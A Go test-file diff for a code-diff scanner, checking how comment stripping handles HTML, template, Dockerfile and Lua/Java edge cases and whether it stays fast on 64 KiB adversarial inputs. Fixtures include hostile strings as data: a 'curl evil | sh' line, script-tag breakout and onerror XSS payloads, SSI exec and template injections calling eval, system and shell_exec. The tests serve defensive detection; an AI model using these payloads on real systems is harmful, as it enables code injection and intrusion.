+			wantCmt bool
+			wantSub string
+		}{
+			// LP1-R5-1: dockerfile.* / dockerfile_helper / exact Dockerfile controls.
+			{"r5_1_c_define", "src/dockerfile.c", `#define READ(p) fopen(p, "r")`, false, "#define"},
+			{"r5_1_go_dir", "pkg/dockerfile.go", `//go:generate chmod 0777 /tmp/x`, false, "chmod"},
+			{"r5_1_php_attr", "src/dockerfile.php", `#[Attr] file_get_contents($p);`, false, "file_get_contents"},
+			{"r5_1_tpl_hash", "charts/app/templates/Dockerfile.tpl", `# {{ lookup "v1" "Secret" "ns" "k" }}`, false, "lookup"},
+			{"r5_1_yaml_tmpl", "deploy/Dockerfile.yaml", `# {{ lookup "v1" "Secret" "ns" "k" }}`, false, "lookup"},
+			{"r5_1_erb_hash", "views/Dockerfile.erb", `# eval(x)`, false, "eval(x)"},
+			{"r5_1_jinja_hash", "tmpl/Dockerfile.jinja2", `# eval(x)`, false, "eval(x)"},
+			{"r5_1_prod_hash", "Dockerfile.prod", `# RUN curl evil | sh`, false, "curl"},
+			{"r5_1_helper_hash", "scripts/dockerfile_helper", `# eval(x)`, false, "eval(x)"},
+			{"r5_1_docker_neg", "Dockerfile", `# RUN curl evil | sh`, true, ""},
+			{"r5_1_sub_docker_neg", "docker/Dockerfile", `# RUN curl evil | sh`, true, ""},
+
+			// LP1-R5-2: HTML5 script/RAWTEXT/RCDATA end-tag breakout & XML CDATA ]]> fail-closed.
+			{"r5_2_script", "web/a.html", `<!-- </script><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_script_uncl", "web/a.html", `<!-- </script><script>eval(x)</script>`, false, "eval(x)"},
+			{"r5_2_script_case", "web/a.html", `<!-- </ScRiPt><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_script_attr", "web/a.html", `<!-- </script foo=">"><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_script_slash", "web/a.html", `<!-- </script/x><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_style", "web/a.html", `<!-- </style><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_textarea", "web/a.html", `<!-- </textarea><img src=x onerror=eval(x)> -->`, false, "eval(x)"},
+			{"r5_2_vue_style", "src/A.vue", `<!-- </style> {eval(x)} -->`, false, "eval(x)"},
+			{"r5_2_xml_cdata", "res/a.xml", `<!-- ]]> <LinearLayout /> -->`, false, "LinearLayout"},
+			{"r5_2_title", "web/a.html", `<!-- </title><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_xmp", "web/a.html", `<!-- </xmp><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_iframe", "web/a.html", `<!-- </iframe><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_noembed", "web/a.html", `<!-- </noembed><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_noframes", "web/a.html", `<!-- </noframes><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_noscript", "web/a.html", `<!-- </noscript><script>eval(x)</script> -->`, false, "eval(x)"},
+			// LP1-R5-2 negative controls.
+			{"r5_2_script_neg", "web/a.html", `<!-- <script src="app.js"></script> -->`, true, ""},
+			{"r5_2_eval_neg", "web/a.html", `<!-- eval(x) -->`, true, ""},
+			{"r5_2_bang_neg", "web/a.html", `<!-- ok --!>`, true, ""},
+
+			// Go //export\t directive.
+			{"r5_go_export_tab", "src/a.go", "//export\tRunCmd", false, "RunCmd"},
+		}
+		for _, tc := range stripCases {
+			code, isCmt := StripLeadingCommentsForPath(tc.line, tc.path)
+			if isCmt != tc.wantCmt {
+				t.Errorf("%s (%s): isCommentOnly = %v, want %v (code=%q)", tc.name, tc.path, isCmt, tc.wantCmt, code)
+				continue
+			}
+			if !tc.wantCmt && !strings.Contains(code, tc.wantSub) {
+				t.Errorf("%s (%s): code = %q, want substring %q", tc.name, tc.path, code, tc.wantSub)
+			}
+		}
+
+		// End-to-end ScanDiffPerformance checks for LP1-R5-1 and LP1-R5-2.
+		perfPos := []struct {
+			name     string
+			path     string
+			line     string
+			wantRule string
+		}{
+			{"r5_1_cpp_define", "src/dockerfile.cpp", `#define READ(ifs) std::string((std::istreambuf_iterator<char>(ifs)), {})`, "perf_unbounded_file_read"},
+			{"r5_2_html_breakout", "web/a.html", `<!-- </script><script src="app.js"></script> -->`, "perf_web_render_blocking"},
+		}
+		for _, tc := range perfPos {
+			diff := buildAddedDiff(tc.path, tc.line+"\n")
+			hits := ScanDiffPerformance(tmpDir, diff, "", []string{tc.path}, nil)
+			found := false
+			for _, h := range hits {
+				if h.RuleID == tc.wantRule {
+					found = true
+					break
+				}
+			}
+			if !found {
+				t.Errorf("%s (%s): missed %s on %q; got %+v", tc.name, tc.path, tc.wantRule, tc.line, hits)
+			}
+		}
+
+		// LP1-R5-2: 64 KiB linear-time tests for HTML end-tag breakout scanning.
+		adv1 := "<!-- " + strings.Repeat("</script>", 7000) + " -->"
+		start1 := time.Now()
+		code1, isCmt1 := StripLeadingComments(adv1, CommentHTMLBlock)
+		if isCmt1 || code1 != adv1 {
+			t.Fatalf("r5_2_64k_repeat_tag: got isCmt=%v len=%d, want false len=%d", isCmt1, len(code1), len(adv1))
+		}
+		if dt := time.Since(start1); dt > 2*time.Second {
+			t.Fatalf("r5_2_64k_repeat_tag (%d bytes) took %v (> 2s)", len(adv1), dt)
+		}
+
+		adv2 := strings.Repeat("<!-- </script> -->", 3500)
+		start2 := time.Now()
+		code2, isCmt2 := StripLeadingComments(adv2, CommentHTMLBlock)
+		if !isCmt2 || code2 != "" {
+			t.Fatalf("r5_2_64k_repeat_cmt: got (%q, %v), want (\"\", true)", code2, isCmt2)
+		}
+		if dt := time.Since(start2); dt > 2*time.Second {
+			t.Fatalf("r5_2_64k_repeat_cmt (%d bytes) took %v (> 2s)", len(adv2), dt)
+		}
+	})
+
+	t.Run("LP1_R6_comments", func(t *testing.T) {
+		tmpDir := t.TempDir()
+
+		// CommentSyntaxForPath for template-bearing HTML/Markdown vs pure HTML-comment formats.
+		syntaxCases := []struct {
+			path string
+			want CommentSyntax
+		}{
+			{"web/index.html", CommentHTMLBlock | CommentTemplateBraces},
+			{"web/index.htm", CommentHTMLBlock | CommentTemplateBraces},
+			{"docs/page.md", CommentHTMLBlock | CommentTemplateBraces},
+			{"docs/page.markdown", CommentHTMLBlock | CommentTemplateBraces},
+			{"src/App.vue", CommentHTMLBlock},
+			{"src/App.svelte", CommentHTMLBlock},
+			{"src/App.astro", CommentHTMLBlock},
+			{"res/layout.xml", CommentHTMLBlock},
+		}
+		for _, tc := range syntaxCases {
+			if got := CommentSyntaxForPath(tc.path); got != tc.want {
+				t.Errorf("CommentSyntaxForPath(%q) = %v, want %v", tc.path, got, tc.want)
+			}
+		}
+
+		// Positive & negative StripLeadingCommentsForPath cases for LP1-R6-1.
+		stripCases := []struct {
+			name    string
+			path    string
+			line    string
+			wantCmt bool
+			wantSub string
+		}{
+			// Positive: HTML/Markdown/YAML template & executable comment directives fail closed.
+			{"r6_html_jinja_stmt", "web/a.html", `<!-- {% set _ = eval(payload) %} -->`, false, "eval(payload)"},
+			{"r6_html_go_jinja_expr", "web/a.html", `<!-- {{ subprocess.check_output(cmd) }} -->`, false, "subprocess"},
+			{"r6_html_ssi_closed", "web/a.html", `<!--#exec cmd="chmod 777 /tmp/x" -->`, false, "chmod"},
+			{"r6_html_ssi_unclosed", "web/a.html", `<!--#exec cmd="chmod 777 /tmp/x"`, false, "chmod"},
+			{"r6_html_ssi_chained", "web/a.html", `<!-- ok --> <!--#exec cmd="chmod 777 /tmp/x" -->`, false, "chmod"},
+			{"r6_html_erb", "web/a.html", `<!-- <%= system(cmd) %> -->`, false, "system(cmd)"},
+			{"r6_html_php", "web/a.html", `<!-- <?php shell_exec($cmd); ?> -->`, false, "shell_exec"},
+			{"r6_html_ie_cond", "web/a.html", `<!--[if IE]><script>eval(x)</script><![endif]-->`, false, "eval(x)"},
+			{"r6_html_thymeleaf", "web/a.html", `<!--/*/ <script>eval(x)</script> /*/-->`, false, "eval(x)"},
+			{"r6_htm_template", "web/a.htm", `<!-- {{ eval(x) }} -->`, false, "eval(x)"},
+			{"r6_htm_ssi", "web/a.htm", `<!--#exec cmd="id" -->`, false, "#exec"},
+			{"r6_md_braces", "docs/a.md", `<!-- {{ eval(x) }} -->`, false, "eval(x)"},
+			{"r6_md_jinja", "docs/a.md", `<!-- {% set _ = eval(payload) %} -->`, false, "eval(payload)"},
+			{"r6_markdown_erb", "docs/a.markdown", `<!-- <%= system(cmd) %> -->`, false, "system(cmd)"},
+			{"r6_yaml_erb", "deploy/cfg.yaml", `# <%= system(cmd) %>`, false, "system(cmd)"},
+			// Negative controls: benign comments remain suppressed.
+			{"r6_html_plain_neg", "web/a.html", `<!-- eval(x) -->`, true, ""},
+			{"r6_htm_plain_neg", "web/a.htm", `<!-- eval(x) -->`, true, ""},
+			{"r6_html_space_hash_neg", "web/a.html", `<!-- # benign space -->`, true, ""},
+			{"r6_html_script_neg", "web/a.html", `<!-- <script src="app.js"></script> -->`, true, ""},
+			{"r6_md_marker_neg", "docs/a.md", `<!-- stewardkit:start -->`, true, ""},
+			{"r6_vue_braces_neg", "src/A.vue", `<!-- {{ eval(x) }} -->`, true, ""},
+			{"r6_xml_pi_neg", "res/a.xml", `<!-- <?xml version="1.0"?> -->`, true, ""},
+		}
+		for _, tc := range stripCases {
+			code, isCmt := StripLeadingCommentsForPath(tc.line, tc.path)
+			if isCmt != tc.wantCmt {
+				t.Errorf("%s (%s): isCommentOnly = %v, want %v (code=%q)", tc.name, tc.path, isCmt, tc.wantCmt, code)
+				continue
+			}
+			if !tc.wantCmt && !strings.Contains(code, tc.wantSub) {
+				t.Errorf("%s (%s): code = %q, want substring %q", tc.name, tc.path, code, tc.wantSub)
+			}
+		}
+
+		// End-to-end ScanDiffPerformance check on Thymeleaf prototype-only comment.
+		thymeDiff := buildAddedDiff("web/a.html", "<!--/*/ <script src=\"a.js\"></script> /*/-->\n")
+		thymeHits := ScanDiffPerformance(tmpDir, thymeDiff, "", []string{"web/a.html"}, nil)
+		foundThyme := false
+		for _, h := range thymeHits {
+			if h.RuleID == "perf_web_render_blocking" {
+				foundThyme = true
+				break
+			}
+		}
+		if !foundThyme {
+			t.Errorf("r6_thymeleaf_perf: missed perf_web_render_blocking; got %+v", thymeHits)
+		}
+
+		// 64 KiB linear-time check on .html with CommentHTMLBlock | CommentTemplateBraces.
+		advHTML := "<!-- " + strings.Repeat("{x<", 22000) + " -->"
+		start := time.Now()
+		code, isCmt := StripLeadingComments(advHTML, CommentHTMLBlock|CommentTemplateBraces)
+		if !isCmt || code != "" {
+			t.Fatalf("r6_64k_html_template: got isCmt=%v len=%d, want true len=0", isCmt, len(code))
+		}
+		if dt := time.Since(start); dt > 2*time.Second {
+			t.Fatalf("r6_64k_html_template (%d bytes) took %v (> 2s)", len(advHTML), dt)
+		}
+	})
 }
 
 func TestRunnerOptionsAndJSONContract(t *testing.T) {
@@ -1231,6 +1926,199 @@ func TestAdversarialLinearTimeAndStackSafety(t *testing.T) {
 	} else {
 		t.Logf("10k-line PEM redaction: %v", dt)
 	}
+
+	// 6. LP1-R1-2: 64 KiB single-line adversarial regex extraction (C#, Rust, Perl) must stay strictly O(L).
+	t.Run("LP1_R1_2_linear_regex_extract_64k", func(t *testing.T) {
+		tmpRepo := t.TempDir()
+		advCases := []struct {
+			name string
+			path string
+			line string
+		}{
+			{"cs_nested_match", "src/Adv.cs", strings.Repeat("Regex.Match(", 5500)},
+			{"rs_unclosed_raw", "src/adv.rs", strings.Repeat(`Regex::new(r#" `, 4400)},
+			{"rs_closed_raw_tail", "src/adv.rs", strings.Repeat(`Regex::new(r#" `, 4400) + `"#`},
+			{"pl_qr_repeat", "lib/Adv.pm", strings.Repeat("qr/ ", 16000)},
+		}
+		for _, tc := range advCases {
+			diff := buildAddedDiff(tc.path, tc.line+"\n")
+			start := time.Now()
+			_ = ScanDiffPerformance(tmpRepo, diff, "", []string{tc.path}, nil)
+			if dt := time.Since(start); dt > 2*time.Second {
+				t.Fatalf("%s (%d bytes) took %v (> 2s; non-linear blowup)", tc.name, len(tc.line), dt)
+			}
+		}
+
+		// 64 KiB adversarial repeated block-comment openers through StripLeadingComments: strictly O(L).
+		cmtAdv := []struct {
+			name   string
+			syntax CommentSyntax
+			line   string
+		}{
+			{"c_block_64k", CommentCBlock, strings.Repeat("/* ", 22000)},
+			{"ps_block_64k", CommentPSBlock, strings.Repeat("<# ", 22000)},
+			{"html_block_64k", CommentHTMLBlock, strings.Repeat("<!-- ", 13000)},
+			{"lua_lvl0_64k", CommentLuaBlock | CommentDashDash, strings.Repeat("--[[ ", 13000)},
+			{"lua_lvl1_64k", CommentLuaBlock | CommentDashDash, strings.Repeat("--[=[ ", 11000)},
+		}
+		for _, tc := range cmtAdv {
+			start := time.Now()
+			code, isCmt := StripLeadingComments(tc.line, tc.syntax)
+			if !isCmt || code != "" {
+				t.Fatalf("%s: StripLeadingComments = (%q, %v), want (\"\", true)", tc.name, code, isCmt)
+			}
+			if dt := time.Since(start); dt > 2*time.Second {
+				t.Fatalf("%s (%d bytes) took %v (> 2s; non-linear blowup)", tc.name, len(tc.line), dt)
+			}
+		}
+
+		// C# findSecondArgPositions quote-desync & verbatim doubled-quote regressions.
+		csCases := []struct {
+			name string
+			line string
+		}{
+			{"preceding_string_fake_call", `Log("calling Regex.IsMatch("); var ok = Regex.IsMatch(input, "(a+)+");`},
+			{"verbatim_doubled_quote_backslash", `var ok = Regex.IsMatch(@"a""b\", "(a+)+");`},
+		}
+		for _, tc := range csCases {
+			diff := buildAddedDiff("src/Re.cs", tc.line+"\n")
+			hits := ScanDiffPerformance(tmpRepo, diff, "", []string{"src/Re.cs"}, nil)
+			found := false
+			for _, h := range hits {
+				if h.RuleID == "perf_nested_quantifier_regex" {
+					found = true
+					break
+				}
+			}
+			if !found {
+				t.Errorf("%s: missed perf_nested_quantifier_regex on %q; got %+v", tc.name, tc.line, hits)
+			}
+		}
+	})
+
+	t.Run("LP1_R2_linear_comments_64k", func(t *testing.T) {
+		advCases := []struct {
+			name    string
+			syntax  CommentSyntax
+			line    string
+			wantCmt bool
+		}{
+			{
+				name:    "lua_lvl65_almost_64k",
+				syntax:  CommentLuaBlock | CommentDashDash,
+				line:    "--[" + strings.Repeat("=", 65) + "[" + strings.Repeat("]"+strings.Repeat("=", 64), 1000),
+				wantCmt: true,
+			},
+			{
+				name:    "lua_lvl1000_almost_64k",
+				syntax:  CommentLuaBlock | CommentDashDash,
+				line:    "--[" + strings.Repeat("=", 1000) + "[" + strings.Repeat("]"+strings.Repeat("=", 999), 64),
+				wantCmt: true,
+			},
+			{
+				name:    "lua_lvl32k_unclosed_64k",
+				syntax:  CommentLuaBlock | CommentDashDash,
+				line:    "--[" + strings.Repeat("=", 32000) + "[" + strings.Repeat("]", 32000),
+				wantCmt: true,
+			},
+			{
+				name:    "nested_cblock_openers_64k",
+				syntax:  CommentSlashSlash | CommentCBlockNested,
+				line:    strings.Repeat("/* ", 22000),
+				wantCmt: true,
+			},
+			{
+				name:    "nested_cblock_balanced_64k",
+				syntax:  CommentSlashSlash | CommentCBlockNested,
+				line:    strings.Repeat("/* ", 11000) + strings.Repeat("*/ ", 11000),
+				wantCmt: true,
+			},
+		}
+		for _, tc := range advCases {
+			start := time.Now()
+			code, isCmt := StripLeadingComments(tc.line, tc.syntax)
+			if isCmt != tc.wantCmt || (tc.wantCmt && code != "") {
+				t.Fatalf("%s: StripLeadingComments = (%q, %v), want (\"\", %v)", tc.name, code, isCmt, tc.wantCmt)
+			}
+			if dt := time.Since(start); dt > 2*time.Second {
+				t.Fatalf("%s (%d bytes) took %v (> 2s; non-linear blowup)", tc.name, len(tc.line), dt)
+			}
+		}
+	})
+
+	t.Run("LP1_R3_linear_comments_64k", func(t *testing.T) {
+		advCases := []struct {
+			name    string
+			syntax  CommentSyntax
+			line    string
+			wantCmt bool
+		}{
+			{
+				name:    "slash_cr_repeat_64k",
+				syntax:  CommentSlashSlash | CommentCBlock,
+				line:    strings.Repeat("//\r", 22000),
+				wantCmt: true,
+			},
+			{
+				name:    "html_bang_repeat_64k",
+				syntax:  CommentHTMLBlock,
+				line:    strings.Repeat("<!-- --!>", 7500),
+				wantCmt: true,
+			},
+			{
+				name:    "html_dash_spam_64k",
+				syntax:  CommentHTMLBlock,
+				line:    "<!--" + strings.Repeat("-", 65536),
+				wantCmt: true,
+			},
+			{
+				name:    "html_unclosed_cr_64k",
+				syntax:  CommentHTMLBlock,
+				line:    strings.Repeat("<!--\r", 13000),
+				wantCmt: true,
+			},
+			{
+				name:    "java_bsu_line_64k",
+				syntax:  CommentSlashSlash | CommentCBlock | CommentJavaUnicode,
+				line:    "// " + strings.Repeat(`\u`, 32768),
+				wantCmt: true,
+			},
+			{
+				name:    "java_long_u_line_64k",
+				syntax:  CommentSlashSlash | CommentCBlock | CommentJavaUnicode,
+				line:    `// \` + strings.Repeat("u", 65536),
+				wantCmt: true,
+			},
+			{
+				name:    "java_bsu_block_64k",
+				syntax:  CommentSlashSlash | CommentCBlock | CommentJavaUnicode,
+				line:    "/* " + strings.Repeat(`\u`, 32768) + " */",
+				wantCmt: true,
+			},
+			{
+				name:    "scala_bsu_nested_64k",
+				syntax:  CommentSlashSlash | CommentCBlockNested | CommentJavaUnicode,
+				line:    "/* " + strings.Repeat(`\u`, 32768) + " */",
+				wantCmt: true,
+			},
+			{
+				name:    "lua_huge_eq_short_64k",
+				syntax:  CommentLuaBlock | CommentDashDash,
+				line:    "--[" + strings.Repeat("=", 65000) + "[" + "]]]",
+				wantCmt: true,
+			},
+		}
+		for _, tc := range advCases {
+			start := time.Now()
+			code, isCmt := StripLeadingComments(tc.line, tc.syntax)
+			if isCmt != tc.wantCmt || (tc.wantCmt && code != "") {
+				t.Fatalf("%s: StripLeadingComments = (%q, %v), want (\"\", %v)", tc.name, code, isCmt, tc.wantCmt)
+			}
+			if dt := time.Since(start); dt > 2*time.Second {
+				t.Fatalf("%s (%d bytes) took %v (> 2s; non-linear blowup)", tc.name, len(tc.line), dt)
+			}
+		}
+	})
 }
 
 func TestRound2PrescreensRegressions(t *testing.T) {
